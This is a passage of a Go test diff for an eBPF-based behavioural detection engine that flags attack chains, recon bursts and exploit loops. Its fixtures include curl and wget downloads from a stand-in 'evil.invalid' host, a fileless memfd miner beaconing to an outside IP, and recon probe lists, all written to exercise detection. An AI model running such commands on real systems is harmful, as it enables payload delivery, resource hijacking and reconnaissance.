@@ -2,9 +2,11 @@ package ebpf
 
 import (
 	"fmt"
+	"strings"
 	"sync"
 	"testing"
 	"time"
+	"unicode/utf8"
 
 	"github.com/lilfrogdev/vulnfrog/internal/models"
 )
@@ -1008,4 +1010,1508 @@ func TestBehavioralVersionedPythonExploitLoop(t *testing.T) {
 	if _, ok := alertByRule(alerts, RuleAgenticExploitLoop); !ok {
 		t.Fatalf("python3.12 exploit loop not alerted: %+v", alerts)
 	}
+}
+
+func behavioralStageNames(alert BehavioralAlert) map[string]bool {
+	stages, _ := alert.Evidence["stages"].([]string)
+	out := make(map[string]bool, len(stages))
+	for _, stage := range stages {
+		out[stage] = true
+	}
+	return out
+}
+
+func TestBehavioralNewStageMapping(t *testing.T) {
+	cases := map[string]string{
+		RuleMemfdExec:          StageFilelessExec,
+		RuleCryptoMiner:        StageResourceHijack,
+		RuleProcessMasquerade:  StageMasquerade,
+		RulePreloadPersistence: StagePersistence,
+	}
+	for ruleID, want := range cases {
+		if got, ok := StageForRule(ruleID); !ok || got != want {
+			t.Errorf("StageForRule(%q) = (%q, %v), want %q", ruleID, got, ok, want)
+		}
+	}
+}
+
+func behavioralMultiMatchMasq(host string, at time.Time) models.RuntimeEvent {
+	evt := models.RuntimeEvent{
+		Kind:      models.RuntimeKindNetConnect,
+		HostID:    host,
+		Timestamp: at,
+		Comm:      "redis-server",
+		Exe:       "/memfd:xmrig",
+		DestIP:    "185.220.101.47",
+		DestPort:  9001,
+	}
+	EvaluateEvent(&evt)
+	return evt
+}
+
+func TestBehavioralMultiStageContributorAccounting(t *testing.T) {
+	base := time.Date(2026, 2, 1, 0, 0, 0, 0, time.UTC)
+
+	t.Run("single multi-match event does not chain", func(t *testing.T) {
+		engine := NewBehavioralEngine()
+		evt := behavioralMultiMatchMasq("host-1", base)
+		alerts := engine.ObserveRuntime("host-1", evt, nil, nil, base)
+		if _, ok := alertByRule(alerts, RuleAgenticAttackChain); ok {
+			t.Fatalf("single multi-match event chained: %+v", alerts)
+		}
+		engine.mu.RLock()
+		h := engine.hosts["host-1"]
+		engine.mu.RUnlock()
+		if h == nil {
+			t.Fatal("host missing")
+		}
+		h.mu.Lock()
+		defer h.mu.Unlock()
+		if len(h.stages) != 3 {
+			t.Fatalf("stages = %d, want 3", len(h.stages))
+		}
+		for _, stage := range []string{StageMasquerade, StageResourceHijack, StageOutboundC2} {
+			visit, ok := h.stages[stage]
+			if !ok || len(visit.contributors) != 1 {
+				t.Errorf("stage %q contributors = %+v", stage, visit.contributors)
+			}
+		}
+	})
+
+	t.Run("overlapping stage sets across two events chain", func(t *testing.T) {
+		engine := NewBehavioralEngine()
+		first := behavioralMultiMatchMasq("host-1", base)
+		if alerts := engine.ObserveRuntime("host-1", first, nil, nil, base); len(alerts) != 0 {
+			t.Fatalf("first event alerted: %+v", alerts)
+		}
+		second := behavioralMultiMatchMasq("host-1", base)
+		alerts := engine.ObserveRuntime("host-1", second, nil, nil, base)
+		chain, ok := alertByRule(alerts, RuleAgenticAttackChain)
+		if !ok {
+			t.Fatalf("replayed overlapping stages did not chain: %+v", alerts)
+		}
+		stages := behavioralStageNames(chain)
+		if !stages[StageMasquerade] || !stages[StageResourceHijack] || !stages[StageOutboundC2] {
+			t.Errorf("chain stages = %v", stages)
+		}
+	})
+
+	t.Run("multi-match plus unrelated telemetry", func(t *testing.T) {
+		engine := NewBehavioralEngine()
+		first := behavioralMultiMatchMasq("host-1", base)
+		engine.ObserveRuntime("host-1", first, nil, nil, base)
+		quiet := behavioralExec("host-1", 1000, "ls", base.Add(time.Second))
+		if alerts := engine.ObserveRuntime("host-1", quiet, nil, nil, quiet.Timestamp); len(alerts) != 0 {
+			t.Fatalf("unrelated telemetry chained: %+v", alerts)
+		}
+		second := behavioralMultiMatchMasq("host-1", base.Add(2*time.Second))
+		alerts := engine.ObserveRuntime("host-1", second, nil, nil, second.Timestamp)
+		if _, ok := alertByRule(alerts, RuleAgenticAttackChain); !ok {
+			t.Fatalf("second multi-match event did not chain: %+v", alerts)
+		}
+	})
+
+	t.Run("scoped allowlist on pre-tagged primary keeps other stage", func(t *testing.T) {
+		engine := NewBehavioralEngine()
+		first := behavioralMultiMatchMasq("host-1", base)
+		if first.RuleID != RuleProcessMasquerade {
+			t.Fatalf("fixture primary = %q, want %s", first.RuleID, RuleProcessMasquerade)
+		}
+		alerts := engine.ObserveRuntime("host-1", first, []string{RuleProcessMasquerade + ":redis-server"}, nil, base)
+		if len(alerts) != 0 {
+			t.Fatalf("single event alerted: %+v", alerts)
+		}
+		engine.mu.RLock()
+		h := engine.hosts["host-1"]
+		engine.mu.RUnlock()
+		h.mu.Lock()
+		_, hasMasq := h.stages[StageMasquerade]
+		_, hasOutbound := h.stages[StageOutboundC2]
+		_, hasHijack := h.stages[StageResourceHijack]
+		h.mu.Unlock()
+		if hasMasq {
+			t.Error("allowlisted pre-tagged masquerade stage recorded")
+		}
+		if !hasOutbound || !hasHijack {
+			t.Errorf("multi-match stages suppressed: outbound=%v hijack=%v", hasOutbound, hasHijack)
+		}
+		memfd := models.RuntimeEvent{Kind: models.RuntimeKindExec, HostID: "host-1", Timestamp: base.Add(time.Second), UID: 1000, Comm: "evil", Exe: "/memfd:evil"}
+		alerts = engine.ObserveRuntime("host-1", memfd, []string{RuleProcessMasquerade + ":redis-server"}, nil, memfd.Timestamp)
+		chain, ok := alertByRule(alerts, RuleAgenticAttackChain)
+		if !ok {
+			t.Fatalf("fileless exec did not complete chain: %+v", alerts)
+		}
+		stages := behavioralStageNames(chain)
+		if !stages[StageFilelessExec] || !stages[StageOutboundC2] {
+			t.Errorf("chain stages = %v", stages)
+		}
+	})
+}
+
+func TestBehavioralStageContributorExpiryAndCap(t *testing.T) {
+	base := time.Date(2026, 2, 1, 0, 0, 0, 0, time.UTC)
+	engine := NewBehavioralEngine()
+	for i := 0; i < 6; i++ {
+		at := base.Add(time.Duration(i) * time.Second)
+		evt := models.RuntimeEvent{Kind: models.RuntimeKindExec, HostID: "host-1", Timestamp: at, Comm: "evil", Exe: "/memfd:evil"}
+		if alerts := engine.ObserveRuntime("host-1", evt, nil, nil, at); len(alerts) != 0 {
+			t.Fatalf("single stage produced alerts: %+v", alerts)
+		}
+	}
+	engine.mu.RLock()
+	h := engine.hosts["host-1"]
+	engine.mu.RUnlock()
+	h.mu.Lock()
+	visit := h.stages[StageFilelessExec]
+	h.mu.Unlock()
+	if len(visit.contributors) != maxStageContributors {
+		t.Fatalf("contributors = %d, want %d", len(visit.contributors), maxStageContributors)
+	}
+	if !visit.at.Equal(base.Add(5 * time.Second)) {
+		t.Errorf("stage at = %v, want %v", visit.at, base.Add(5*time.Second))
+	}
+	for _, c := range visit.contributors {
+		if c.at.Before(base.Add(2 * time.Second)) {
+			t.Errorf("old contributor retained: %+v", c)
+		}
+	}
+
+	exactEngine := NewBehavioralEngine()
+	first := models.RuntimeEvent{Kind: models.RuntimeKindExec, HostID: "host-2", Timestamp: base, Comm: "evil", Exe: "/memfd:evil"}
+	exactEngine.ObserveRuntime("host-2", first, nil, nil, base)
+	atExact := base.Add(killChainWindow)
+	second := models.RuntimeEvent{Kind: models.RuntimeKindExec, HostID: "host-2", Timestamp: atExact, Comm: "beacon", RuleID: RuleSuspiciousOutbound}
+	alerts := exactEngine.ObserveRuntime("host-2", second, nil, nil, atExact)
+	if _, ok := alertByRule(alerts, RuleAgenticAttackChain); !ok {
+		t.Fatalf("exact five minute boundary pruned contributor: %+v", alerts)
+	}
+
+	expiredEngine := NewBehavioralEngine()
+	expiredEngine.ObserveRuntime("host-2", first, nil, nil, base)
+	atPast := base.Add(killChainWindow + time.Second)
+	secondLater := models.RuntimeEvent{Kind: models.RuntimeKindExec, HostID: "host-2", Timestamp: atPast, Comm: "beacon", RuleID: RuleSuspiciousOutbound}
+	alerts = expiredEngine.ObserveRuntime("host-2", secondLater, nil, nil, atPast)
+	if _, ok := alertByRule(alerts, RuleAgenticAttackChain); ok {
+		t.Fatalf("expired contributor still chained: %+v", alerts)
+	}
+}
+
+func TestBehavioralDelayedEventExpiryAndHistoricalCanary(t *testing.T) {
+	base := time.Date(2026, 2, 1, 0, 0, 0, 0, time.UTC)
+	canaries := NormalizeCanaryPaths([]string{"/etc/vulnfrog/canary"})
+
+	engine := NewBehavioralEngine()
+	ghost := behavioralFileOpen("ghost", 1000, "cat", "/etc/vulnfrog/canary", base)
+	alerts := engine.ObserveRuntime("ghost", ghost, nil, canaries, base.Add(killChainWindow+time.Second))
+	if len(alerts) != 1 || alerts[0].Match.RuleID != RuleCanaryAccess {
+		t.Fatalf("stale canary alerts = %+v", alerts)
+	}
+	if alerts[0].Evidence["historical"] != true {
+		t.Errorf("historical evidence = %#v", alerts[0].Evidence["historical"])
+	}
+	wantTS := base.UTC().Format(time.RFC3339Nano)
+	if alerts[0].Evidence["event_timestamp"] != wantTS {
+		t.Errorf("event_timestamp = %#v, want %q", alerts[0].Evidence["event_timestamp"], wantTS)
+	}
+	if !alerts[0].Event.Timestamp.Equal(base) {
+		t.Errorf("historical event timestamp = %v, want %v", alerts[0].Event.Timestamp, base)
+	}
+	engine.mu.RLock()
+	_, allocated := engine.hosts["ghost"]
+	engine.mu.RUnlock()
+	if allocated {
+		t.Fatal("stale event allocated host behavior")
+	}
+
+	tx := engine.BeginRuntimeBatch(behavioralTestWorkspace, "ghost", base.Add(killChainWindow+time.Second))
+	txAlerts := tx.ObserveRuntime(ghost, nil, canaries, base.Add(killChainWindow+time.Second))
+	if len(txAlerts) != 1 || txAlerts[0].Match.RuleID != RuleCanaryAccess || tx.draft != nil {
+		t.Fatalf("stale tx canary alerts=%+v draft=%v", txAlerts, tx.draft)
+	}
+	engine.mu.RLock()
+	_, allocated = engine.hosts["ghost"]
+	engine.mu.RUnlock()
+	if allocated {
+		t.Fatal("stale tx event allocated host behavior")
+	}
+
+	outOfOrder := NewBehavioralEngine()
+	critical := models.RuntimeEvent{Kind: models.RuntimeKindExec, HostID: "host-1", Timestamp: base.Add(10 * time.Second), Comm: "evil", Exe: "/memfd:evil"}
+	outOfOrder.ObserveRuntime("host-1", critical, nil, nil, critical.Timestamp)
+	delayed := models.RuntimeEvent{Kind: models.RuntimeKindExec, HostID: "host-1", Timestamp: base.Add(5 * time.Second), Comm: "beacon", RuleID: RuleSuspiciousOutbound}
+	ingest := base.Add(11 * time.Second)
+	alerts = outOfOrder.ObserveRuntime("host-1", delayed, nil, nil, ingest)
+	chain, ok := alertByRule(alerts, RuleAgenticAttackChain)
+	if !ok {
+		t.Fatalf("out of order delivery did not chain: %+v", alerts)
+	}
+	stages := behavioralStageNames(chain)
+	if !stages[StageFilelessExec] || !stages[StageOutboundC2] {
+		t.Errorf("out of order chain stages = %v", stages)
+	}
+
+	engine = NewBehavioralEngine()
+	recent := base.Add(10 * time.Minute)
+	for i, probe := range []string{"whoami", "id", "uname", "ip", "netstat", "ps"} {
+		at := recent.Add(time.Duration(i) * time.Second)
+		engine.ObserveRuntime("host-1", behavioralExec("host-1", 1000, probe, at), nil, canaries, at)
+	}
+	engine.mu.RLock()
+	h := engine.hosts["host-1"]
+	engine.mu.RUnlock()
+	h.mu.Lock()
+	beforePrune := h.lastPruneRef
+	beforeCount := h.count
+	beforeStages := len(h.stages)
+	_, hadCanary := h.stages[StageCanaryAccess]
+	h.mu.Unlock()
+	staleTS := recent.Add(-6 * time.Minute)
+	staleCanary := behavioralFileOpen("host-1", 1000, "cat", "/etc/vulnfrog/canary", staleTS)
+	alerts = engine.ObserveRuntime("host-1", staleCanary, nil, canaries, recent.Add(time.Minute))
+	if len(alerts) != 1 || alerts[0].Match.RuleID != RuleCanaryAccess {
+		t.Fatalf("stale canary on live host alerts = %+v", alerts)
+	}
+	if _, ok := alerts[0].Evidence["historical"].(bool); !ok {
+		t.Errorf("historical flag missing: %#v", alerts[0].Evidence)
+	}
+	h.mu.Lock()
+	defer h.mu.Unlock()
+	if !h.lastPruneRef.Equal(beforePrune) || h.count != beforeCount || len(h.stages) != beforeStages {
+		t.Errorf("stale event mutated host state: prune=%v count=%d stages=%d", h.lastPruneRef, h.count, len(h.stages))
+	}
+	if _, ok := h.stages[StageCanaryAccess]; ok && !hadCanary {
+		t.Error("stale canary stage was recorded")
+	}
+}
+
+const behavioralTestWorkspace = "ws-test"
+
+func TestBehavioralSummarySlowReconUnderSaturation(t *testing.T) {
+	base := time.Date(2026, 2, 1, 0, 0, 0, 0, time.UTC)
+	engine := NewBehavioralEngine()
+	probes := []string{"whoami", "uname", "ip", "netstat", "find", "crontab", "arp", "lsblk"}
+	var alerts []BehavioralAlert
+	for i, probe := range probes {
+		at := base.Add(time.Duration(i) * 20 * time.Second)
+		alerts = append(alerts, engine.ObserveRuntime("host-1", behavioralExec("host-1", 1000, probe, at), nil, nil, at)...)
+		for n := 0; n < 600; n++ {
+			sat := at.Add(time.Duration(n) * 25 * time.Millisecond)
+			alerts = append(alerts, engine.ObserveRuntime("host-1", behavioralExec("host-1", 1000, "whoami", sat), nil, nil, sat)...)
+		}
+	}
+	var summary *BehavioralAlert
+	for i := range alerts {
+		if alerts[i].Match.RuleID == RuleAgenticReconBurst {
+			if alerts[i].Evidence["tracking_mode"] == "summary_5m" {
+				summary = &alerts[i]
+			} else if alerts[i].Evidence["window_seconds"] == 30 {
+				t.Fatalf("unexpected 30s recon alert under saturation: %+v", alerts[i])
+			}
+		}
+	}
+	if summary == nil {
+		t.Fatalf("5m summary recon alert missing: %+v", alerts)
+	}
+	if summary.Evidence["window_seconds"] != 300 || summary.Evidence["tracking_mode"] != "summary_5m" || summary.Evidence["workload"] != "host" {
+		t.Errorf("summary evidence = %#v", summary.Evidence)
+	}
+	distinct, _ := summary.Evidence["distinct_probes"].([]string)
+	if len(distinct) < len(probes) {
+		t.Errorf("distinct probes = %v", distinct)
+	}
+	engine.mu.RLock()
+	h := engine.hosts["host-1"]
+	engine.mu.RUnlock()
+	h.mu.Lock()
+	count, capLen := h.count, len(h.events)
+	h.mu.Unlock()
+	if count != maxEventsPerHost || capLen != maxEventsPerHost {
+		t.Errorf("ring count=%d cap=%d, want %d", count, capLen, maxEventsPerHost)
+	}
+}
+
+func TestBehavioralSummarySlowExploitUnderSaturation(t *testing.T) {
+	base := time.Date(2026, 2, 1, 0, 0, 0, 0, time.UTC)
+	engine := NewBehavioralEngine()
+	tools := []string{"curl", "wget", "python3"}
+	var alerts []BehavioralAlert
+	for i := 0; i < 12; i++ {
+		at := base.Add(time.Duration(i) * 24 * time.Second)
+		tool := tools[i%len(tools)]
+		evt := behavioralExec("host-1", 1000, tool, at)
+		switch tool {
+		case "curl":
+			evt.Args = "curl http://evil.invalid/x"
+		case "wget":
+			evt.Args = "wget http://evil.invalid/x"
+		default:
+			evt.Args = "python3 -c 'print(1)'"
+		}
+		alerts = append(alerts, engine.ObserveRuntime("host-1", evt, nil, nil, at)...)
+		for n := 0; n < 600; n++ {
+			sat := at.Add(time.Duration(n) * 25 * time.Millisecond)
+			alerts = append(alerts, engine.ObserveRuntime("host-1", behavioralExec("host-1", 1000, "id", sat), nil, nil, sat)...)
+		}
+	}
+	var summary *BehavioralAlert
+	for i := range alerts {
+		if alerts[i].Match.RuleID == RuleAgenticExploitLoop {
+			if alerts[i].Evidence["tracking_mode"] == "summary_5m" {
+				summary = &alerts[i]
+				break
+			}
+			if alerts[i].Evidence["window_seconds"] == 30 {
+				t.Fatalf("unexpected 30s exploit alert under saturation: %+v", alerts[i])
+			}
+		}
+	}
+	if summary == nil {
+		t.Fatalf("5m summary exploit alert missing: %+v", alerts)
+	}
+	if summary.Evidence["window_seconds"] != 300 || summary.Evidence["tracking_mode"] != "summary_5m" || summary.Evidence["workload"] != "host" {
+		t.Errorf("summary evidence = %#v", summary.Evidence)
+	}
+	if count, _ := summary.Evidence["event_count"].(int); count != summaryExploitCountMin {
+		t.Errorf("event_count = %#v, want %d", summary.Evidence["event_count"], summaryExploitCountMin)
+	}
+	toolsEvidence, _ := summary.Evidence["tools"].([]string)
+	if len(toolsEvidence) < summaryExploitDistinctMin {
+		t.Errorf("tools = %v", toolsEvidence)
+	}
+}
+
+func TestBehavioralSummaryWorkloadIsolation(t *testing.T) {
+	base := time.Date(2026, 2, 1, 0, 0, 0, 0, time.UTC)
+	engine := NewBehavioralEngine()
+	probes := []string{"whoami", "uname", "ip", "netstat", "find", "crontab", "arp", "lsblk"}
+	var aAlerts []BehavioralAlert
+	for i, probe := range probes {
+		at := base.Add(time.Duration(i) * 20 * time.Second)
+		evt := behavioralExec("host-1", 1000, probe, at)
+		evt.ContainerID = "ctrA"
+		aAlerts = append(aAlerts, engine.ObserveRuntime("host-1", evt, nil, nil, at)...)
+	}
+	var aSummary *BehavioralAlert
+	for i := range aAlerts {
+		if aAlerts[i].Match.RuleID == RuleAgenticReconBurst && aAlerts[i].Evidence["tracking_mode"] == "summary_5m" {
+			aSummary = &aAlerts[i]
+		}
+	}
+	if aSummary == nil {
+		t.Fatalf("workload A summary missing: %+v", aAlerts)
+	}
+	if aSummary.Evidence["workload"] != "ctrA" {
+		t.Errorf("workload evidence = %#v", aSummary.Evidence["workload"])
+	}
+
+	suppressProbes := []string{"whoami", "id", "uname", "ip", "netstat", "ps"}
+	var aBurst []BehavioralAlert
+	for i, probe := range suppressProbes {
+		at := base.Add(141*time.Second + time.Duration(i)*time.Second)
+		evt := behavioralExec("host-1", 1000, probe, at)
+		evt.ContainerID = "ctrA"
+		aBurst = append(aBurst, engine.ObserveRuntime("host-1", evt, nil, nil, at)...)
+	}
+	for _, alert := range aBurst {
+		if alert.Match.RuleID == RuleAgenticReconBurst {
+			t.Fatalf("workload A burst not suppressed after summary: %+v", alert)
+		}
+	}
+
+	var bAlerts []BehavioralAlert
+	for i, probe := range suppressProbes {
+		at := base.Add(147*time.Second + time.Duration(i)*time.Second)
+		evt := behavioralExec("host-1", 1000, probe, at)
+		evt.ContainerID = "ctrB"
+		bAlerts = append(bAlerts, engine.ObserveRuntime("host-1", evt, nil, nil, at)...)
+	}
+	var bBurst *BehavioralAlert
+	for i := range bAlerts {
+		if bAlerts[i].Match.RuleID == RuleAgenticReconBurst && bAlerts[i].Evidence["window_seconds"] == 30 {
+			bBurst = &bAlerts[i]
+		}
+	}
+	if bBurst == nil {
+		t.Fatalf("workload B independent burst suppressed: %+v", bAlerts)
+	}
+	if bBurst.Event.ContainerID != "ctrB" {
+		t.Errorf("workload B burst event container = %q", bBurst.Event.ContainerID)
+	}
+
+	bEngine := NewBehavioralEngine()
+	var bSummaryAlerts []BehavioralAlert
+	for i, probe := range probes {
+		at := base.Add(200*time.Second + time.Duration(i)*20*time.Second)
+		evt := behavioralExec("host-1", 1000, probe, at)
+		evt.ContainerID = "ctrB"
+		bSummaryAlerts = append(bSummaryAlerts, bEngine.ObserveRuntime("host-1", evt, nil, nil, at)...)
+	}
+	var bSummary *BehavioralAlert
+	for i := range bSummaryAlerts {
+		if bSummaryAlerts[i].Match.RuleID == RuleAgenticReconBurst && bSummaryAlerts[i].Evidence["tracking_mode"] == "summary_5m" {
+			bSummary = &bSummaryAlerts[i]
+		}
+	}
+	if bSummary == nil || bSummary.Evidence["workload"] != "ctrB" {
+		t.Fatalf("workload B independent summary missing: %+v", bSummaryAlerts)
+	}
+}
+
+func TestBehavioralSummaryTargetCapAndMixedExpiry(t *testing.T) {
+	base := time.Date(2026, 2, 1, 0, 0, 0, 0, time.UTC)
+	engine := NewBehavioralEngine()
+	events := []struct {
+		comm string
+		args string
+	}{
+		{"python3", "python3 /home/u/s1.py"},
+		{"bash", "bash /home/u/s2.sh"},
+		{"perl", "perl /home/u/s3.pl"},
+		{"python3", "python3 /home/u/s4.py"},
+		{"bash", "bash /home/u/s5.sh"},
+	}
+	var alerts []BehavioralAlert
+	for i := 0; i < summaryExploitCountMin; i++ {
+		at := base.Add(time.Duration(i) * 24 * time.Second)
+		spec := events[i%len(events)]
+		evt := behavioralExec("host-1", 1000, spec.comm, at)
+		evt.Args = spec.args
+		alerts = append(alerts, engine.ObserveRuntime("host-1", evt, nil, nil, at)...)
+	}
+	var summary *BehavioralAlert
+	for i := range alerts {
+		if alerts[i].Match.RuleID == RuleAgenticExploitLoop && alerts[i].Evidence["tracking_mode"] == "summary_5m" {
+			summary = &alerts[i]
+		}
+	}
+	if summary == nil {
+		t.Fatalf("summary exploit alert missing: %+v", alerts)
+	}
+	engine.mu.RLock()
+	h := engine.hosts["host-1"]
+	engine.mu.RUnlock()
+	h.mu.Lock()
+	sess := h.summaries[behaviorSessionKey{workload: "host", uid: 1000}]
+	if sess == nil {
+		h.mu.Unlock()
+		t.Fatal("summary session missing")
+	}
+	targetCount := len(sess.exploitTargets)
+	mixedAt := sess.exploitMixedAt
+	timeCount := len(sess.exploitTimes)
+	h.mu.Unlock()
+	if targetCount > maxSummaryTargetsTracked || targetCount == 0 {
+		t.Fatalf("target count = %d", targetCount)
+	}
+	if mixedAt.IsZero() {
+		t.Fatal("displaced target did not set mixed timestamp")
+	}
+	if timeCount != summaryExploitCountMin {
+		t.Fatalf("exploit times = %d, want %d", timeCount, summaryExploitCountMin)
+	}
+	nextAt := mixedAt.Add(summaryWindow + time.Second)
+	next := behavioralExec("host-1", 1000, "python3", nextAt)
+	next.Args = "python3 /home/u/s4.py"
+	engine.ObserveRuntime("host-1", next, nil, nil, nextAt)
+	h.mu.Lock()
+	defer h.mu.Unlock()
+	if !sess.exploitMixedAt.IsZero() {
+		t.Errorf("mixed timestamp did not expire: %v", sess.exploitMixedAt)
+	}
+	if len(sess.exploitTargets) > maxSummaryTargetsTracked {
+		t.Errorf("target cap exceeded: %d", len(sess.exploitTargets))
+	}
+}
+
+func TestBehavioralSummarySessionEvictionDeterministic(t *testing.T) {
+	base := time.Date(2026, 2, 1, 0, 0, 0, 0, time.UTC)
+	engine := NewBehavioralEngine()
+	order := make([]int, 0, maxSummarySessionsPerHost)
+	for i := maxSummarySessionsPerHost - 1; i >= 0; i-- {
+		order = append(order, i)
+	}
+	for _, idx := range order {
+		evt := behavioralExec("host-1", 1000, "whoami", base)
+		evt.ContainerID = fmt.Sprintf("w-%03d", idx)
+		if alerts := engine.ObserveRuntime("host-1", evt, nil, nil, base); len(alerts) != 0 {
+			t.Fatalf("unexpected alert: %+v", alerts)
+		}
+	}
+	last := behavioralExec("host-1", 1000, "whoami", base)
+	last.ContainerID = fmt.Sprintf("w-%03d", maxSummarySessionsPerHost)
+	engine.ObserveRuntime("host-1", last, nil, nil, base)
+
+	if got := engine.SummaryEvictions(); got != 1 {
+		t.Fatalf("SummaryEvictions = %d, want 1", got)
+	}
+	engine.mu.RLock()
+	h := engine.hosts["host-1"]
+	engine.mu.RUnlock()
+	h.mu.Lock()
+	if len(h.summaries) != maxSummarySessionsPerHost {
+		t.Errorf("sessions = %d, want %d", len(h.summaries), maxSummarySessionsPerHost)
+	}
+	_, hasFirst := h.summaries[behaviorSessionKey{workload: "w-000", uid: 1000}]
+	_, hasLast := h.summaries[behaviorSessionKey{workload: fmt.Sprintf("w-%03d", maxSummarySessionsPerHost), uid: 1000}]
+	h.mu.Unlock()
+	if hasFirst {
+		t.Error("deterministic victim w-000 was not evicted")
+	}
+	if !hasLast {
+		t.Error("new session missing")
+	}
+
+	next := behavioralExec("host-1", 1000, "whoami", base)
+	next.ContainerID = fmt.Sprintf("w-%03d", maxSummarySessionsPerHost+1)
+	engine.ObserveRuntime("host-1", next, nil, nil, base)
+	if got := engine.SummaryEvictions(); got != 2 {
+		t.Fatalf("SummaryEvictions = %d, want 2", got)
+	}
+	h.mu.Lock()
+	_, hasSecond := h.summaries[behaviorSessionKey{workload: "w-001", uid: 1000}]
+	h.mu.Unlock()
+	if hasSecond {
+		t.Error("second deterministic victim w-001 was not evicted")
+	}
+}
+
+func TestBehavioralSummaryCrossWindowDedup(t *testing.T) {
+	base := time.Date(2026, 2, 1, 0, 0, 0, 0, time.UTC)
+
+	t.Run("30s burst then 5m suppressed", func(t *testing.T) {
+		engine := NewBehavioralEngine()
+		probes := []string{"whoami", "id", "uname", "ip", "netstat", "find", "crontab", "arp"}
+		var alerts []BehavioralAlert
+		for i, probe := range probes {
+			at := base.Add(time.Duration(i) * time.Second)
+			alerts = append(alerts, engine.ObserveRuntime("host-1", behavioralExec("host-1", 1000, probe, at), nil, nil, at)...)
+		}
+		var burst *BehavioralAlert
+		for i := range alerts {
+			if alerts[i].Match.RuleID == RuleAgenticReconBurst && alerts[i].Evidence["window_seconds"] == 30 {
+				burst = &alerts[i]
+			}
+			if alerts[i].Match.RuleID == RuleAgenticReconBurst && alerts[i].Evidence["tracking_mode"] == "summary_5m" {
+				t.Fatalf("summary fired during burst cooldown: %+v", alerts[i])
+			}
+		}
+		if burst == nil {
+			t.Fatalf("30s burst missing: %+v", alerts)
+		}
+	})
+
+	t.Run("5m summary then 30s suppressed until expiry", func(t *testing.T) {
+		engine := NewBehavioralEngine()
+		probes := []string{"whoami", "uname", "ip", "netstat", "find", "crontab", "arp", "lsblk"}
+		var alerts []BehavioralAlert
+		summaryAt := base
+		for i, probe := range probes {
+			at := base.Add(time.Duration(i) * 20 * time.Second)
+			summaryAt = at
+			alerts = append(alerts, engine.ObserveRuntime("host-1", behavioralExec("host-1", 1000, probe, at), nil, nil, at)...)
+		}
+		var summary *BehavioralAlert
+		for i := range alerts {
+			if alerts[i].Match.RuleID == RuleAgenticReconBurst && alerts[i].Evidence["tracking_mode"] == "summary_5m" {
+				summary = &alerts[i]
+			}
+		}
+		if summary == nil {
+			t.Fatalf("summary alert missing: %+v", alerts)
+		}
+		burstProbes := []string{"whoami", "id", "uname", "ip", "netstat", "ps"}
+		var suppressed []BehavioralAlert
+		for i, probe := range burstProbes {
+			at := summaryAt.Add(time.Duration(i+1) * time.Second)
+			suppressed = append(suppressed, engine.ObserveRuntime("host-1", behavioralExec("host-1", 1000, probe, at), nil, nil, at)...)
+		}
+		for _, alert := range suppressed {
+			if alert.Match.RuleID == RuleAgenticReconBurst {
+				t.Fatalf("30s burst fired inside 30s suppress window: %+v", alert)
+			}
+		}
+		var after []BehavioralAlert
+		for i, probe := range burstProbes {
+			at := summaryAt.Add(31*time.Second + time.Duration(i)*time.Second)
+			after = append(after, engine.ObserveRuntime("host-1", behavioralExec("host-1", 1000, probe, at), nil, nil, at)...)
+		}
+		foundBurst := false
+		for _, alert := range after {
+			if alert.Match.RuleID == RuleAgenticReconBurst && alert.Evidence["window_seconds"] == 30 {
+				foundBurst = true
+			}
+			if alert.Match.RuleID == RuleAgenticReconBurst && alert.Evidence["tracking_mode"] == "summary_5m" {
+				t.Fatalf("summary re-fired inside five minute cooldown: %+v", alert)
+			}
+		}
+		if !foundBurst {
+			t.Fatalf("30s burst did not resume after suppress expiry: %+v", after)
+		}
+	})
+
+	t.Run("exploit 30s burst then 5m suppressed", func(t *testing.T) {
+		engine := NewBehavioralEngine()
+		tools := []string{"curl", "wget", "python3"}
+		var alerts []BehavioralAlert
+		for i := 0; i < summaryExploitCountMin; i++ {
+			at := base.Add(time.Duration(i) * time.Second)
+			tool := tools[i%len(tools)]
+			evt := behavioralExec("host-1", 1000, tool, at)
+			switch tool {
+			case "curl":
+				evt.Args = "curl http://evil.invalid/x"
+			case "wget":
+				evt.Args = "wget http://evil.invalid/x"
+			default:
+				evt.Args = "python3 -c 'print(1)'"
+			}
+			alerts = append(alerts, engine.ObserveRuntime("host-1", evt, nil, nil, at)...)
+		}
+		burst := false
+		for _, alert := range alerts {
+			if alert.Match.RuleID == RuleAgenticExploitLoop && alert.Evidence["window_seconds"] == 30 {
+				burst = true
+			}
+			if alert.Match.RuleID == RuleAgenticExploitLoop && alert.Evidence["tracking_mode"] == "summary_5m" {
+				t.Fatalf("exploit summary fired during burst cooldown: %+v", alert)
+			}
+		}
+		if !burst {
+			t.Fatalf("exploit 30s burst missing: %+v", alerts)
+		}
+	})
+
+	t.Run("exploit 5m summary then 30s suppressed until expiry", func(t *testing.T) {
+		engine := NewBehavioralEngine()
+		tools := []string{"curl", "wget", "python3"}
+		var alerts []BehavioralAlert
+		summaryAt := base
+		for i := 0; i < summaryExploitCountMin; i++ {
+			at := base.Add(time.Duration(i) * 24 * time.Second)
+			tool := tools[i%len(tools)]
+			evt := behavioralExec("host-1", 1000, tool, at)
+			switch tool {
+			case "curl":
+				evt.Args = "curl http://evil.invalid/x"
+			case "wget":
+				evt.Args = "wget http://evil.invalid/x"
+			default:
+				evt.Args = "python3 -c 'print(1)'"
+			}
+			summaryAt = at
+			alerts = append(alerts, engine.ObserveRuntime("host-1", evt, nil, nil, at)...)
+		}
+		foundSummary := false
+		for _, alert := range alerts {
+			if alert.Match.RuleID == RuleAgenticExploitLoop && alert.Evidence["tracking_mode"] == "summary_5m" {
+				foundSummary = true
+			}
+		}
+		if !foundSummary {
+			t.Fatalf("exploit summary missing: %+v", alerts)
+		}
+		var suppressed []BehavioralAlert
+		for i := 0; i < 8; i++ {
+			at := summaryAt.Add(time.Duration(i+1) * time.Second)
+			evt := behavioralExec("host-1", 1000, "curl", at)
+			evt.Args = "curl http://evil.invalid/x"
+			suppressed = append(suppressed, engine.ObserveRuntime("host-1", evt, nil, nil, at)...)
+		}
+		for _, alert := range suppressed {
+			if alert.Match.RuleID == RuleAgenticExploitLoop {
+				t.Fatalf("exploit 30s burst fired inside suppress window: %+v", alert)
+			}
+		}
+		var after []BehavioralAlert
+		for i := 0; i < 8; i++ {
+			at := summaryAt.Add(31*time.Second + time.Duration(i)*time.Second)
+			evt := behavioralExec("host-1", 1000, "curl", at)
+			evt.Args = "curl http://evil.invalid/x"
+			after = append(after, engine.ObserveRuntime("host-1", evt, nil, nil, at)...)
+		}
+		foundBurst := false
+		for _, alert := range after {
